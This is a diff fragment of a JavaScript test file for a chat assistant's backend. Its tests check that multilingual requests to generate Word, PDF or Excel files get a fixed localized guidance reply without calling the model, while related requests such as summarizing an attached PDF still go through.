+    en: "Create a Word document",
+    tr: "Türkçe Excel dosyası hazırla",
+    es: "Crea un PDF en español",
+    ru: "Сделай файл PDF на русском",
+  })) {
+    const response = await f.ask({ stream: true, messages: [{ role: "user", content }] });
+    const events = sse(await response.text());
+    const result = events.at(-1);
+    assert.equal(result.done, true);
+    assert.equal(events.some(event => event.status === "searching"), false);
+    assert.equal(result.reply, ui[lang].fileGuidance);
+    assert.match(result.reply, /Word.*PDF.*Excel/);
+    assert.equal((await f.chatRepository.getById(result.chatId, f.ownerA)).messages.at(-1).content, result.reply);
+    assert.equal(f.calls.length, 0);
+  }
+});
+
+test("Ask keeps file analysis, ordinary writing and follow-up generation available", async t => {
+  const f = await fixture(t);
+  const response = await f.ask({ messages: [{ role: "user", content: "Biznes plan hazırla və PDF sənədi kimi təqdim et." }] });
+  const result = await response.json();
+  assert.equal(result.reply, ui.az.fileGuidance);
+  assert.equal(f.calls.length, 0);
+  const next = await f.ask({ chatId: result.chatId, chatRevision: result.chatRevision, messages: [{ role: "user", content: "Tam mətni burada hazırla" }] });
+  assert.equal(next.status, 200);
+  assert.equal(f.calls.length, 1);
+  for (const content of ["Summarize my attached PDF", "Prepare a plan", "How do I create a PDF?", "Create a word cloud"]) {
+    assert.equal((await f.ask({ messages: [{ role: "user", content }] })).status, 200);
+  }
+  assert.equal(f.calls.length, 5);
 });
